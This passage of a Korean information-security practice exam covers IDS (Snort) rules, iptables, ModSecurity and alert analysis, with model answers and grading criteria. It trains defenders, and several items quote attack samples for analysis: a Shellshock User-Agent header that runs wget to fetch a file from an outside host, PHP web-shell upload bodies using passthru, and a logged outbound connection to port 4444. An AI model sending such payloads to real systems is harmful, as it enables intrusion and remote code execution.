+<p>해설: 응답은 서버 → 클라이언트이므로 서버 주소와 서버 포트가 화살표 왼쪽(출발지)에 오고, 클라이언트의 임의 포트는 오른쪽 any다. 이 룰의 경보는 출발지가 내부 서버로 찍히므로, 출발지만 보고 "내부 서버가 공격한다"로 읽거나 서버를 차단하면 안 된다. 공격자는 목적지 쪽이다. 같은 구조의 룰은 <a href="../concepts/k16-security-devices.html#s7">개념편 7.3</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q17">
+<div class="q-head"><span class="q-no">17</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">DNS 룰</span><span class="tag">난이도 중</span></div>
+<p class="q-body">외부에서 내부 DNS 서버(변수 DNS_SERVERS)로 오는 영역 전송 요청을 탐지하는 룰이다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>alert (가) $EXTERNAL_NET any -&gt; $DNS_SERVERS 53 (msg:"DNS full zone transfer request"; flow:to_server,established; content:"|00 00 FC 00 01|"; offset:(나); sid:1000744; rev:1;)</code></pre></div>
+<p class="q-body">(가) 헤더의 프로토콜 칸에 들어갈 값을 쓰시오. (나) DNS 메시지의 질문 영역이 시작하는 위치를 offset 값으로 쓰고, 그 값이 되는 이유를 쓰시오. (다) content의 <code>00 FC</code> 두 바이트가 뜻하는 것을 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) tcp (나) 14. TCP로 보내는 DNS(Domain Name System) 메시지는 앞에 2바이트 길이 필드가 붙고 이어서 12바이트 DNS 헤더가 오므로, 질문 영역은 2 + 12 = 14번 바이트부터다. (다) 질의 유형(QTYPE) 252, 곧 AXFR(전체 영역 전송[Zone Transfer])</p>
+<p>채점 기준(3점): 칸당 1점. (나)는 값 0.5점, 근거(길이 필드 2 + 헤더 12) 0.5점. 12만 쓰면 길이 필드를 놓친 것이므로 값 0점. (가)에 udp는 0점.</p>
+<p>해설: 일반 DNS 질의는 주로 UDP(User Datagram Protocol)를 쓰지만 영역 전송은 TCP로 한다. 헤더 안의 트랜잭션 ID 같은 값이 우연히 같은 바이트열이 되는 오탐을 막으려고 offset으로 헤더를 건너뛴다. 찾는 바이트열은 질의 이름 끝의 0x00, QTYPE 0x00FC(252, AXFR), QCLASS 0x0001(IN)이다. 배포 룰에는 질의 이름이 최소 한 글자 레이블을 가진다고 보고 <code>offset:15</code>로 쓴 것도 있다. 근본 대책은 룰이 아니라 DNS 서버에서 영역 전송을 허용할 대상(보조 서버)을 제한하는 설정이다. 룰은 <a href="../concepts/k16-security-devices.html#s7">개념편 7.4</a>, 영역 전송의 원리는 <a href="../concepts/k10-app-protocols.html">K10</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q18">
+<div class="q-head"><span class="q-no">18</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">웹 셸 룰</span><span class="tag">난이도 상</span></div>
+<p class="q-body">다음 룰의 옵션 부분이 요청 (가)~(다)에 각각 일치하는지 쓰시오. 세 요청 모두 외부에서 웹 서버의 80번으로 가는 성립된 세션의 요청이다.</p>
+<div class="q-box"><pre><code>(msg:"WEB-ATTACK PHP passthru upload"; flow:to_server,established; content:"POST"; http_method; content:"&lt;?php"; nocase; http_client_body; content:"passthru("; nocase; http_client_body; distance:0; sid:1000745; rev:1;)</code></pre>
+<p>(가) <code>POST /upload.php</code>, 본문: <code>…&lt;?PHP passthru($_GET['c']); ?&gt;…</code></p>
+<p>(나) <code>POST /upload.php</code>, 본문: <code>…passthru('ls'); /* memo */ &lt;?php echo 1; ?&gt;…</code></p>
+<p>(다) <code>GET /upload.php?x=&lt;?php%20passthru('id');?&gt;</code>, 본문 없음</p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) 일치 (나) 불일치 (다) 불일치</p>
+<p>채점 기준(3점): 칸당 1점.</p>
+<p>해설: content 셋은 각각 다른 버퍼를 본다. 첫째는 메서드 버퍼에서 POST, 둘째·셋째는 요청 본문 버퍼에서 <code>&lt;?php</code>와 <code>passthru(</code>를 찾는다. 셋째 content의 <code>distance:0</code>은 "같은 본문 버퍼 안에서 둘째 content가 일치한 끝 뒤에"라는 순서 조건이다. (가) POST이고, 본문에서 <code>&lt;?PHP</code>가 nocase로 맞고 그 뒤에 <code>passthru(</code>가 있어 일치한다. (나) 두 문자열이 모두 본문에 있지만 <code>passthru(</code>가 <code>&lt;?php</code>보다 앞에 있고 그 뒤에는 없으므로 순서 조건에서 불일치다. (다) 메서드가 GET이라 첫 content부터 불일치이고, 문자열도 본문이 아니라 URI에 있다. 웹 셸(Web Shell) 업로드 탐지 룰은 <a href="../concepts/k16-security-devices.html#s7">개념편 7.5</a>, 업로드 취약점(Vulnerability)은 <a href="../concepts/k11-web-app-vuln.html">K11</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q19">
+<div class="q-head"><span class="q-no">19</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">HTTP 헤더 룰</span><span class="tag">난이도 하</span></div>
+<p class="q-body">웹 서버 앞의 IDS에 다음 요청이 잡혔다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>GET /cgi-bin/status.cgi HTTP/1.1
+Host: www.example.com
+User-Agent: () { :; }; /bin/bash -c "wget http://203.0.113.66/x -O /tmp/x"</code></pre></div>
+<p class="q-body">(가) 이 공격이 노리는 취약점의 이름을 쓰시오. (나) 이런 요청을 탐지하는 룰에서 찾을 고정 문자열(content 값)을 공백까지 정확히 쓰시오. (다) 그 content 뒤에 붙일 HTTP 버퍼 수식어를 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) Shellshock(Bash 환경 변수 함수 정의 처리 취약점) (나) <code>() {</code> (다) http_header</p>
+<p>인정 답안: (가) 한글 음역 표기, "Bash 함수 정의 취약점"처럼 내용으로 쓴 이름. (나) 16진수 표기 등 같은 바이트열을 나타낸 것.</p>
+<p>채점 기준(3점): 칸당 1점. (나)에 공백을 뺀 <code>(){</code>는 이 요청의 <code>() {</code>와 바이트열이 달라 맞지 않으므로 0점.</p>
+<p>해설: 공격자는 User-Agent·Referer 같은 요청 헤더에 Bash 함수 정의 <code>() {</code>와 그 뒤의 명령을 넣는다. CGI(Common Gateway Interface) 프로그램이 헤더 값을 환경 변수로 넘기고 취약한 Bash가 그 정의 뒤의 명령까지 실행하는 것이 이 취약점이다. 이 요청은 실행되면 외부에서 파일을 내려받는다. 룰은 <code>content:"() {"; http_header;</code>에 <code>flow:to_server,established;</code>를 함께 쓴다. 룰은 <a href="../concepts/k16-security-devices.html#s7">개념편 7.6</a>, 취약점의 원리는 <a href="../concepts/k19-major-vulns.html">K19</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q20">
+<div class="q-head"><span class="q-no">20</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">경보 집계</span><span class="tag">난이도 상</span></div>
+<p class="q-body">다음은 Snort 경보 파일 /var/log/snort/alert의 전체 내용이다(분류 칸 생략). 물음에 답하시오.</p>
+<div class="q-box"><pre><code>12/09-02:11:05.120331  [**] [1:1000512:1] SQLi UNION SELECT in URI [**] [Priority: 1] {TCP} 198.51.100.40:53011 -&gt; 192.168.10.10:80
+12/09-02:11:07.443120  [**] [1:1000512:1] SQLi UNION SELECT in URI [**] [Priority: 1] {TCP} 198.51.100.40:53019 -&gt; 192.168.10.10:80
+12/09-02:13:40.010954  [**] [1:1000743:1] INFO-LEAK passwd in response [**] [Priority: 2] {TCP} 192.168.10.10:80 -&gt; 203.0.113.9:40410
+12/09-02:15:22.871400  [**] [1:1000301:2] SSH brute force [**] [Priority: 1] {TCP} 203.0.113.9:44120 -&gt; 192.168.10.30:22
+12/09-02:16:01.902277  [**] [1:1000512:1] SQLi UNION SELECT in URI [**] [Priority: 1] {TCP} 203.0.113.9:40477 -&gt; 192.168.10.10:80</code></pre></div>
+<p class="q-body">(가) <code>grep -o '\[1:[0-9]*:[0-9]*\]' /var/log/snort/alert | sort | uniq -c | sort -rn</code>의 출력 첫 줄을 쓰시오. (나) <code>grep -o '} [0-9.]*' /var/log/snort/alert | awk '{print $2}' | sort | uniq -c | sort -rn</code>의 출력에서 192.168.10.10은 몇 건으로 나오는지 쓰고, 이 주소를 공격자로 보면 안 되는 이유를 쓰시오. (다) (나)의 출력만 보면 198.51.100.40과 203.0.113.9가 같은 건수다. 경보 내용을 모두 따졌을 때 더 많은 경보에 관련된 외부 주소를 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) <code>3 [1:1000512:1]</code> (나) 1건. 이 경보(sid 1000743)는 서버가 보내는 응답을 검사하는 룰이라 출발지 칸에 내부 웹 서버가 찍힌 것이고, 실제 상대(공격자)는 목적지 203.0.113.9다. (다) 203.0.113.9</p>
+<p>인정 답안: (가) uniq -c가 붙이는 앞 공백을 둔 형태(<code>      3 [1:1000512:1]</code>).</p>
+<p>채점 기준(3점): 칸당 1점. (나)는 건수 0.5점, 이유 0.5점. (다)에 198.51.100.40은 0점.</p>
+<p>해설: (가) 첫 명령은 [gid:sid:rev]별로 센다. 1000512가 3건, 1000743·1000301이 1건씩이다. (나) 둘째 명령은 프로토콜 표시 <code>{TCP}</code> 뒤의 첫 IP, 곧 출발지만 센다. <code>[0-9.]*</code>는 숫자와 점만 잡으므로 콜론 앞에서 끊겨 포트가 빠진다. 결과는 198.51.100.40이 2건, 203.0.113.9가 2건, 192.168.10.10이 1건이다. (다) 응답 룰 경보의 목적지까지 넣으면 203.0.113.9는 SSH(Secure Shell) 무차별 대입, SQL 인젝션(SQL Injection) 시도, 그리고 passwd 내용을 담은 응답을 받은 것까지 3건이다. 출발지 순위표는 요청 룰만 공정하게 세므로, 응답 룰이 섞인 경보 파일에서는 목적지 쪽도 함께 봐야 한다. 집계 명령은 <a href="../concepts/k16-security-devices.html#s8">개념편 8.1</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q21">
+<div class="q-head"><span class="q-no">21</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">iptables 체인</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<p class="q-body">리눅스 게이트웨이에서 다음 각 규칙이 들어갈 체인 이름을 쓰시오.</p>
+<div class="q-box"><p>(가) 게이트웨이 자신에게 접속하는 SSH를 관리망에서만 허용</p><p>(나) 공인 주소 80번으로 온 요청의 목적지를 내부 웹 서버로 바꾸는 규칙(nat 테이블)</p><p>(다) (나)로 목적지가 바뀐 요청을 허용하는 규칙(filter 테이블)</p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) INPUT, (나) PREROUTING, (다) FORWARD</p>
+<p>채점 기준(3점): 칸당 1점. 대소문자는 구분하지 않는다.</p>
+<p>해설: 목적지가 자기 자신이면 INPUT, 거쳐 가면 FORWARD, 자기가 만들어 내보내면 OUTPUT이다. NAT(Network Address Translation) 가운데 목적지 주소를 바꾸는 DNAT(Destination NAT)는 라우팅 결정 전인 PREROUTING에서 일어나므로, FORWARD 규칙에는 바뀐 뒤의 내부 주소를 쓴다.</p>
+</details>
+</section>
+
+<section class="q" id="q22">
+<div class="q-head"><span class="q-no">22</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">iptables 명령</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">메일 서버의 INPUT 체인 1번에는 이미 "모든 출발지의 TCP 25번 허용" 규칙이 있다. 스팸을 보내는 대역 198.51.100.0/24에서 오는 모든 패킷을 버리는 규칙을, 이 허용 규칙보다 먼저 적용되도록 INPUT 체인의 맨 앞에 넣는 명령을 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> <code>iptables -I INPUT -s 198.51.100.0/24 -j DROP</code></p>
+<p>인정 답안: 위치를 적은 <code>iptables -I INPUT 1 -s 198.51.100.0/24 -j DROP</code>, <code>-j REJECT</code>(버린다는 요구와 다르지만 차단 목적은 달성, 부분 점수).</p>
+<p>채점 기준(3점): <code>-I INPUT</code>(또는 <code>-I INPUT 1</code>) 1.5점, <code>-s 198.51.100.0/24</code> 1점, <code>-j DROP</code> 0.5점(REJECT는 0점). <code>-A</code>를 쓰면 체인 끝에 붙어 1번 허용 규칙에 가려지므로 <code>-I</code> 점수 0. <code>-I INPUT 2</code>처럼 1번 아래에 넣어도 25번 포트로 오는 스팸은 1번에서 허용되므로 0점.</p>
+<p>해설: iptables는 위에서부터 처음 맞는 규칙으로 판정한다. <code>-A</code>(append)는 끝에 붙이고, <code>-I</code>(insert)는 번호를 생략하면 1번 자리에 넣으며 원래 1번이던 허용 규칙은 2번으로 밀린다. 대역은 CIDR(Classless Inter-Domain Routing) 표기 그대로 <code>-s</code>에 쓴다.</p>
+</details>
+</section>
+
+<section class="q" id="q23">
+<div class="q-head"><span class="q-no">23</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">iptables 타깃</span><span class="tag">난이도 중</span></div>
+<p class="q-body">TCP 23번으로 오는 연결 시도를 거부하되, 상대가 응답 대기 시간을 기다리지 않도록 TCP RST 패킷을 돌려주는 iptables 규칙을 쓰시오(INPUT 체인 끝에 추가).</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> <code>iptables -A INPUT -p tcp --dport 23 -j REJECT --reject-with tcp-reset</code></p>
+<p>인정 답안: <code>--dport</code> 대신 긴 형식 <code>--destination-port</code>. <code>-I INPUT</code>은 체인 맨 앞에 넣으므로 "끝에 추가" 조건에 맞지 않는다.</p>
+<p>채점 기준(3점): <code>-p tcp --dport 23</code> 1점, <code>-j REJECT</code> 1점, <code>--reject-with tcp-reset</code> 1점. 옵션 없이 REJECT만 쓰면 기본값인 ICMP 포트 도달 불가(Port Unreachable)가 가므로 마지막 1점 감점. DROP은 응답을 보내지 않으므로 타깃 2점 모두 0점.</p>
+<p>해설: DROP은 아무 응답 없이 버려 상대가 응답 대기 시간이 끝날 때까지 기다리게 하고, REJECT는 거부 사실을 알린다. 외부 공격자에게는 정보를 덜 주는 DROP을, 내부 사용자에게는 빠른 실패를 알리는 REJECT를 쓰는 경우가 많다. <code>--dport</code>는 <code>-p tcp</code> 없이 쓸 수 없고, <code>tcp-reset</code>도 TCP만 맞는 규칙에서만 쓸 수 있다. 타깃별 응답은 <a href="../concepts/k16-security-devices.html#s9">개념편 9.1</a>의 표에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q24">
+<div class="q-head"><span class="q-no">24</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">limit 계산</span><span class="tag">난이도 상</span></div>
+<p class="q-body">다음 두 규칙만 있는 상태에서 ping 요청 10개가 거의 동시에(0.1초 안에) 도착했다. 허용되는 개수를 쓰고, 공격자가 같은 속도로 ping을 계속 보낼 때 시간이 지나면 초당 몇 개가 허용되는지 쓰시오.</p>
+<div class="q-box"><pre><code>iptables -A INPUT -p icmp --icmp-type echo-request -m limit --limit 2/s --limit-burst 4 -j ACCEPT
+iptables -A INPUT -p icmp --icmp-type echo-request -j DROP</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 처음 4개 허용(6개 DROP), 이후 초당 2개</p>
+<p>채점 기준(3점): 각 1.5점. 처음에 2개라고 쓰면 0점(burst를 무시).</p>
+<p>해설: limit는 토큰 버킷(Token Bucket)이다. 버킷에 처음 burst 4개의 토큰이 있고 패킷 하나가 토큰 하나를 쓴다. 0.1초 동안 새로 채워지는 토큰은 0.2개라 아직 한 개가 되지 않으므로 4개만 첫 규칙에 맞고, 나머지 6개는 첫 규칙에 맞지 않아 둘째 규칙에서 버려진다. 이후 토큰은 초당 2개씩 채워지므로 지속 공격 중 허용량은 초당 2개다. limit 규칙 뒤에 DROP이 없으면 한도를 넘은 패킷이 다른 규칙이나 정책으로 통과할 수 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q25">
+<div class="q-head"><span class="q-no">25</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">recent</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 규칙이 있는 서버에 같은 IP가 0초부터 10초 간격으로 SSH 새 연결을 계속 시도한다. 몇 번째 시도(몇 초)부터 차단되는지 쓰시오.</p>
+<div class="q-box"><pre><code>iptables -A INPUT -p tcp --dport 22 -m conntrack --ctstate NEW -m recent --set --name SSH
+iptables -A INPUT -p tcp --dport 22 -m conntrack --ctstate NEW -m recent --update --seconds 60 --hitcount 5 --name SSH -j DROP
+iptables -A INPUT -p tcp --dport 22 -m conntrack --ctstate NEW -j ACCEPT</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 5번째 시도(40초)부터</p>
+<p>인정 답안: "40초 시도부터".</p>
+<p>채점 기준(3점): 5번째(40초) 3점. 6번째(50초)는 0점(첫 줄이 먼저 기록한다는 점을 놓침).</p>
+<p>해설: 첫 줄이 새 연결마다 출발지를 목록에 기록하고, 둘째 줄이 최근 60초 안 기록이 hitcount 이상이면 버린다. 첫 줄이 먼저 실행되므로 n번째 시도 때 기록은 n개다. 0·10·20·30·40초의 5번째 시도에서 기록이 5개가 되어 차단된다. --hitcount는 "이상"이다.</p>
+</details>
+</section>
+
+<section class="q" id="q26">
+<div class="q-head"><span class="q-no">26</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">LOG 기록</span><span class="tag">난이도 중</span></div>
+<p class="q-body">웹 서버 192.168.10.10의 iptables는 INPUT·OUTPUT 정책이 모두 DROP이고, 각 체인 끝에 정책으로 버려질 패킷을 기록하는 LOG 규칙이 있다. 커널 로그에서 다음 기록을 찾았다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>Dec  9 03:27:44 web01 kernel: OUT-DROP: IN= OUT=eth0 SRC=192.168.10.10 DST=203.0.113.66 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=31877 DF PROTO=TCP SPT=48122 DPT=4444 WINDOW=64240 RES=0x00 SYN URGP=0</code></pre></div>
+<p class="q-body">(가) 이 기록을 남긴 체인을 쓰고, 기록의 어느 칸으로 그렇게 판단하는지 쓰시오. (나) 이 패킷이 기존 연결의 응답인지 새 연결 시도인지 쓰고 근거를 쓰시오. (다) 이 기록에서 의심할 수 있는 침해 행위를 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) OUTPUT. <code>IN=</code>이 비어 있고 <code>OUT=eth0</code>만 있으므로 서버 자신이 만들어 내보낸 패킷이다. (나) 새 연결 시도. 플래그가 SYN뿐이고, 웹 서버가 출발지 포트 48122(임의 포트)에서 외부의 4444번으로 연결을 여는 패킷이다. (다) 서버가 장악되어 외부 공격자 서버로 연결을 여는 리버스 셸(Reverse Shell)이나 악성코드(Malware)의 C&amp;C(Command and Control) 접속 시도</p>
+<p>인정 답안: (가) 접두어 OUT-DROP만 근거로 쓴 것은 0.5점(접두어는 관리자가 붙인 이름일 뿐이다). (다) "외부로 자료를 빼내려는 연결", "악성코드 내려받기 시도".</p>
+<p>채점 기준(3점): 칸당 1점. (가)는 체인 0.5점, 근거(IN·OUT 칸) 0.5점. (나)는 판정 0.5점, 근거(SYN 또는 서버가 연결을 여는 방향) 0.5점.</p>
+<p>해설: LOG 기록에서 INPUT은 OUT이 비어 있고, OUTPUT은 IN이 비어 있으며, FORWARD는 둘 다 있다. 웹 서버는 원래 들어온 요청에 응답만 하므로, 서버가 먼저 외부의 낯선 포트로 SYN을 보내는 일은 정상 업무에 없다. 출력 방향까지 기본 거부(Default Deny)로 둔 Egress 필터링(Egress Filtering)이 이 연결을 막았고 LOG가 그 흔적을 남겼다. 다음 조치는 서버 격리, 연결을 연 프로세스 확인(<code>ss -tnp</code> 등), 같은 목적지로의 다른 기록 조회다. 기록 읽는 법은 <a href="../concepts/k16-security-devices.html#s12">개념편 12.3</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q27">
+<div class="q-head"><span class="q-no">27</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">방화벽 관리 도구</span><span class="tag">난이도 하</span></div>
+<p class="q-body">다른 관리 도구로 쓴 정책을 iptables 기준으로 옮기려 한다. 물음에 답하시오.</p>
+<div class="q-box"><p>(가) <code>ufw default deny incoming</code>과 같은 효과를 내는 iptables 명령(INPUT 체인)</p><p>(나) nftables의 input 체인 규칙 <code>ip saddr 10.0.5.0/24 tcp dport 3306 accept</code>와 같은 iptables 규칙(INPUT 체인 끝에 추가)</p><p>(다) firewalld에서 <code>firewall-cmd</code>로 바꾼 설정이 재시작 뒤에도 남도록 할 때 붙이는 옵션</p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) <code>iptables -P INPUT DROP</code> (나) <code>iptables -A INPUT -s 10.0.5.0/24 -p tcp --dport 3306 -j ACCEPT</code> (다) <code>--permanent</code></p>
+<p>인정 답안: (나) 옵션 순서가 다른 형태, <code>--dport</code> 대신 <code>--destination-port</code>. (다) "--permanent를 붙이고 --reload로 적용".</p>
+<p>채점 기준(3점): 칸당 1점. (가)에 <code>-P INPUT REJECT</code>는 정책으로 쓸 수 없는 타깃이므로 0점. (나)에 <code>-p tcp</code>를 빠뜨리면 <code>--dport</code>를 쓸 수 없으므로 0.5점.</p>
+<p>해설: 수신 기본 거부는 iptables에서 INPUT의 기본 정책(<code>-P</code>)이다. nftables의 <code>ip saddr</code>는 출발지, <code>tcp dport</code>는 목적지 포트다. firewalld는 <code>--permanent</code>를 붙인 변경을 설정 파일에 저장하고 <code>firewall-cmd --reload</code>로 적용하며, 이 옵션 없이 바꾼 것은 즉시 적용되지만 재시작하면 사라진다. firewalld가 켜진 서버에 iptables 명령으로 직접 규칙을 넣으면 충돌하므로 관리 도구는 하나로 통일한다. 대응표는 <a href="../concepts/k16-security-devices.html#s12">개념편 12.4</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q28">
+<div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">경보 튜닝</span><span class="tag">난이도 중</span></div>
+<p class="q-body">관리망의 취약점 점검 서버 192.168.99.50이 매주 점검을 돌릴 때마다 웹 디렉터리 스캔을 탐지하는 룰(gid 1, sid 1000620)의 경보가 수백 건씩 난다. 룰 파일은 고치지 않고, 이 점검 서버가 일으키는 이 룰의 경보만 나오지 않게 하면서 다른 출발지의 같은 룰 경보는 그대로 나오게 하는 threshold.conf 설정 한 줄을 쓰시오. 이 룰은 클라이언트가 서버로 보내는 요청을 검사한다.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> <code>suppress gen_id 1, sig_id 1000620, track by_src, ip 192.168.99.50</code></p>
+<p>인정 답안: <code>ip 192.168.99.50/32</code>.</p>
+<p>채점 기준(3점): <code>suppress gen_id 1, sig_id 1000620</code> 1점, <code>track by_src</code> 1점, <code>ip 192.168.99.50</code> 1점. track·ip 없이 쓰면 그 룰의 경보가 출발지와 관계없이 모두 꺼지므로 1점만. <code>track by_dst</code>는 둘째 1점 0점. event_filter를 쓰면 경보가 줄 뿐 없어지지 않으므로 0점.</p>
+<p>해설: suppress는 조건에 맞는 경보의 출력만 끈다. 확인된 오탐은 이처럼 출발지(또는 목적지) 범위를 좁혀 끈다. 요청을 검사하는 룰에서 점검 서버는 출발지이므로 by_src다. 응답을 검사하는 룰이라면 점검 서버가 목적지가 되어 by_dst로 쓴다. 범위 없는 suppress나 룰 주석 처리는 같은 룰이 잡아야 할 실제 공격까지 미탐(False Negative)으로 만든다.</p>
+</details>
+</section>
+
+<section class="q" id="q29">
+<div class="q-head"><span class="q-no">29</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">솔루션</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">다음 설명에 해당하는 보안 솔루션을 각각 쓰시오.</p>
+<div class="q-box"><p>(가) 단말이 내부망에 접속하려 할 때 사용자 인증과 백신·패치 설치 상태를 검사해, 기준을 지키지 않은 단말은 격리 구역으로 보낸다.</p><p>(나) 여러 보안장비·서버의 로그를 수집·정규화해 상관 분석하고 장기 보관하며, 규정 준수 보고서를 만든다.</p><p>(다) 문서 파일 자체를 암호화하고 열람·인쇄·복사 권한을 붙여, 파일이 외부로 나가도 권한 없는 사람은 열 수 없게 한다.</p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) NAC(Network Access Control), (나) SIEM(Security Information and Event Management), (다) DRM(Digital Rights Management)</p>
+<p>인정 답안: (가) "네트워크 접근통제(Network Access Control)", (나) 보안 정보 및 이벤트 관리(ESM[Enterprise Security Management]은 부분 점수), (다) 디지털 저작권 관리(Digital Rights Management), 문서 보안.</p>
+<p>채점 기준(3점): 칸당 1점. (다)에 DLP는 0점.</p>
+<p>해설: NAC는 접속 전 단말 검사, SIEM은 로그 수집·상관 분석·보관, DRM은 문서 자체 암호화(Encryption)와 권한 통제다. 정보 유출 방지(DLP, Data Loss Prevention)는 나가는 통신·매체의 내용을 검사해 막는 솔루션으로, 파일 자체를 암호화하는 DRM과 구별한다.</p>
+</details>
+</section>
+
+<section class="q" id="q30">
+<div class="q-head"><span class="q-no">30</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">WAF 룰</span><span class="tag">난이도 중</span></div>
+<p class="q-body">웹 서버 앞에 새로 둔 오픈소스 WAF(ModSecurity)의 설정 일부다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>SecRuleEngine DetectionOnly
+SecRule ARGS "@rx (?i)&lt;script" "id:100231,phase:2,deny,status:403,log,msg:'XSS script tag in args'"</code></pre></div>
+<p class="q-body">(가) 지금 설정에서 요청 매개변수에 <code>&lt;Script&gt;</code>가 든 요청이 오면 어떻게 처리되는지 쓰시오. (나) 오탐 검토를 마치고 이 룰로 실제 차단을 시작하려면 첫 줄을 어떻게 바꾸는지 쓰시오. (다) (나)로 바꾼 뒤 이 룰에 걸린 클라이언트가 받는 HTTP 상태 코드를 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) 룰에는 맞아 기록(로그)만 남고, 차단되지 않은 채 웹 서버로 전달된다. (나) <code>SecRuleEngine On</code> (다) 403</p>
+<p>채점 기준(3점): 칸당 1점. (가)에 "403으로 차단된다"는 0점, "탐지되지 않는다"도 0점(<code>(?i)</code>로 대소문자를 무시하므로 맞는다).</p>
+<p>해설: <code>DetectionOnly</code>는 룰이 맞아도 차단하지 않고 기록만 하는 모드다. 도입 초기에 이 모드로 오탐을 걸러 낸 뒤 <code>On</code>으로 바꾸는 것은 IPS를 탐지 모드로 먼저 운영하는 것과 같은 원칙이다. <code>ARGS</code>는 쿼리 문자열과 본문 매개변수 전부, <code>@rx</code>는 정규식 연산자, <code>phase:2</code>는 요청 본문까지 읽은 뒤 검사, <code>deny,status:403</code>은 차단하고 403을 돌려준다는 뜻이다. 웹 방화벽(WAF, Web Application Firewall)은 방화벽이 허용한 포트 안의 HTTP 내용을 보는 장비이고, HTTPS(HTTP over TLS)는 WAF에서 TLS(Transport Layer Security)를 종단하거나 앞단에서 복호화(Decryption)해야 검사할 수 있다. 룰 읽는 법은 <a href="../concepts/k16-security-devices.html#s13">개념편 13절</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q31">
+<div class="q-head"><span class="q-no">31</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">장애 동작</span><span class="tag">난이도 중</span></div>
+<p class="q-body">쇼핑몰 웹 서버 앞에 인라인으로 설치한 IPS의 장애 시간대 기록이다. (가) 이 IPS에 설정된 장애 동작 방식의 이름을 쓰고, (나) 보고서에 "장애 시간 동안 IPS 경보가 0건이므로 공격은 없었다"고 쓰면 안 되는 이유를 한 줄로 쓰시오.</p>
+<div class="q-box"><pre><code>02:10:04  ips01  engine: inspection process terminated (signal 11)
+02:10:05  ips01  hw: segment 1 (port1-port2) state changed: inspect -&gt; direct
+02:10~02:41  web01  응답 시간 정상, 접속 실패 0건
+02:10~02:41  ips01  탐지·차단 기록 0건
+02:41:30  ips01  engine: inspection process restarted
+02:41:31  ips01  hw: segment 1 (port1-port2) state changed: direct -&gt; inspect</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) fail-open (나) 장애 동안 트래픽이 검사 없이 그대로 통과했으므로, 경보 0건은 탐지가 멈춘 결과일 뿐이다. 그 시간대에 들어온 공격은 탐지·차단되지 않았을 수 있어 웹 서버 로그 등 다른 기록으로 확인해야 한다.</p>
